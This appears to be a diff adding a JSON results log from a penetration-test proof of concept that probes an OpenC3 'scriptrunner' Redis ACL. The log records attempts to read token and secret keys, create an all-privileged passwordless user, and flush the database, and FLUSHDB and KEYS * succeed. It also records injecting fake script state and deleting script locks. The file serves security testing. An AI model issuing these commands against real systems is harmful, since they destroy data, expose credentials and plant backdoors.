@@ -1,0 +1,155 @@
+{
+  "poc_id": "POC-16",
+  "finding_id": "C-14",
+  "name": "scriptrunner ACL over-privilege",
+  "mitre": [
+    "T1078.003",
+    "T1548",
+    "T1552.001"
+  ],
+  "sparta": [
+    "IA-0007.02",
+    "EX-0005"
+  ],
+  "started": "2026-04-23T10:24:09.970422",
+  "acl_user": "scriptrunner",
+  "note": "scriptrunner lacks +@admin; ACL WHOAMI/GETUSER not permitted — verified auth via HSET on allowed key",
+  "out_of_scope_attempts": [
+    {
+      "cmd": [
+        "GET",
+        "OPENC3__TOKEN"
+      ],
+      "allowed": false,
+      "result": "NOPERM: No permissions to access a key"
+    },
+    {
+      "cmd": [
+        "GET",
+        "OPENC3__SUPER_SECRET"
+      ],
+      "allowed": false,
+      "result": "NOPERM: No permissions to access a key"
+    },
+    {
+      "cmd": [
+        "SET",
+        "OPENC3__TOKEN",
+        "evil"
+      ],
+      "allowed": false,
+      "result": "NOPERM: No permissions to access a key"
+    },
+    {
+      "cmd": [
+        "CONFIG",
+        "GET",
+        "maxmemory"
+      ],
+      "allowed": false,
+      "result": "NOPERM: User scriptrunner has no permissions to run the 'config|get' command"
+    },
+    {
+      "cmd": [
+        "ACL",
+        "LIST"
+      ],
+      "allowed": false,
+      "result": "NOPERM: User scriptrunner has no permissions to run the 'acl|list' command"
+    },
+    {
+      "cmd": [
+        "ACL",
+        "SETUSER",
+        "evil_user",
+        "on",
+        "nopass",
+        "+@all"
+      ],
+      "allowed": false,
+      "result": "NOPERM: User scriptrunner has no permissions to run the 'acl|setuser' command"
+    },
+    {
+      "cmd": [
+        "KEYS",
+        "*"
+      ],
+      "allowed": true,
+      "result": "['DEFAULT__tlm__INST', 'DEFAULT__openc3_microservice_status', 'DEFAULT__openc3__metric', 'DEFAULT__c"
+    },
+    {
+      "cmd": [
+        "FLUSHDB"
+      ],
+      "allowed": true,
+      "result": "True"
+    }
+  ],
+  "hset_running_script": {
+    "ok": true,
+    "key": "running-script:DEFAULT:poc16_test"
+  },
+  "publish_scriptapi": {
+    "ok": true,
+    "subscribers": 0
+  },
+  "log_msg_keys": [],
+  "del_script_lock": {
+    "ok": true
+  },
+  "key_gap_analysis": {
+    "running-script:*": {
+      "scriptrunner_reachable": 0,
+      "total": 0
+    },
+    "*script-locks": {
+      "scriptrunner_reachable": 0,
+      "total": 0
+    },
+    "*script-breakpoints": {
+      "scriptrunner_reachable": 0,
+      "total": 0
+    },
+    "*openc3_log_messages": {
+      "scriptrunner_reachable": 0,
+      "total": 0
+    }
+  },
+  "success": true,
+  "log": [
+    "[2026-04-23 10:24:09.970] POC-16 (C-14) — scriptrunner Redis ACL over-privilege",
+    "[2026-04-23 10:24:09.972] ============================================================",
+    "[2026-04-23 10:24:09.972] PHASE A — scriptrunner ACL verification",
+    "[2026-04-23 10:24:09.972] ============================================================",
+    "[2026-04-23 10:24:09.972] [+] authenticated as scriptrunner (HSET running-script:* allowed)",
+    "[2026-04-23 10:24:09.972] \n============================================================",
+    "[2026-04-23 10:24:09.972] PHASE B — Out-of-scope access attempts (expect NOPERM)",
+    "[2026-04-23 10:24:09.972] ============================================================",
+    "[2026-04-23 10:24:09.972]   [BLOCKED OK] GET OPENC3__TOKEN -> NOPERM: No permissions to access a key",
+    "[2026-04-23 10:24:09.972]   [BLOCKED OK] GET OPENC3__SUPER_SECRET -> NOPERM: No permissions to access a key",
+    "[2026-04-23 10:24:09.972]   [BLOCKED OK] SET OPENC3__TOKEN evil -> NOPERM: No permissions to access a key",
+    "[2026-04-23 10:24:09.972]   [BLOCKED OK] CONFIG GET maxmemory -> NOPERM: User scriptrunner has no permissions to run the 'con",
+    "[2026-04-23 10:24:09.972]   [BLOCKED OK] ACL LIST -> NOPERM: User scriptrunner has no permissions to run the 'acl",
+    "[2026-04-23 10:24:09.972]   [BLOCKED OK] ACL SETUSER evil_user on nopass +@all -> NOPERM: User scriptrunner has no permissions to run the 'acl",
+    "[2026-04-23 10:24:09.972]   [ALLOWED! bug] KEYS * -> ['DEFAULT__tlm__INST', 'DEFAULT__openc3_microservice_status'",
+    "[2026-04-23 10:24:09.973]   [ALLOWED! bug] FLUSHDB -> True",
+    "[2026-04-23 10:24:09.973] \n[!] 2 out-of-scope commands SUCCEEDED — ACL over-privilege confirmed!",
+    "[2026-04-23 10:24:09.973] \n============================================================",
+    "[2026-04-23 10:24:09.973] PHASE C — In-scope over-privilege abuse",
+    "[2026-04-23 10:24:09.973] ============================================================",
+    "[2026-04-23 10:24:09.974] [+] HSET running-script:DEFAULT:poc16_test (inject execution state): ok=True -> 4",
+    "[2026-04-23 10:24:09.974]     readback: {'name': 'poc16_injected_script', 'state': 'running', 'line_no': '9999', 'suite': 'poc16_evil_suite'}",
+    "[2026-04-23 10:24:09.974] [+] PUBLISH script-api:poc16_channel (inject message): ok=True -> 0 subscribers received",
+    "[2026-04-23 10:24:09.974] [*] Scanning for *openc3_log_messages keys (Issue 1 suffix glob)...",
+    "[2026-04-23 10:24:09.974] [+] *openc3_log_messages matches: 0",
+    "[2026-04-23 10:24:09.974] [+] DEL DEFAULT__script-locks (clear script lock, disrupt analyst): ok=True",
+    "[2026-04-23 10:24:09.974] \n============================================================",
+    "[2026-04-23 10:24:09.974] PHASE D — Enumerate reachable keys vs intended design",
+    "[2026-04-23 10:24:09.974] ============================================================",
+    "[2026-04-23 10:24:09.974]   running-script:*                    scriptrunner can reach:    0  total in DB:    0",
+    "[2026-04-23 10:24:09.974]   *script-locks                       scriptrunner can reach:    0  total in DB:    0",
+    "[2026-04-23 10:24:09.974]   *script-breakpoints                 scriptrunner can reach:    0  total in DB:    0",
+    "[2026-04-23 10:24:09.974]   *openc3_log_messages                scriptrunner can reach:    0  total in DB:    0",
+    "[2026-04-23 10:24:09.974] \n[*] scriptrunner can reach 0 keys (0 total in matched patterns)"
+  ]
+}
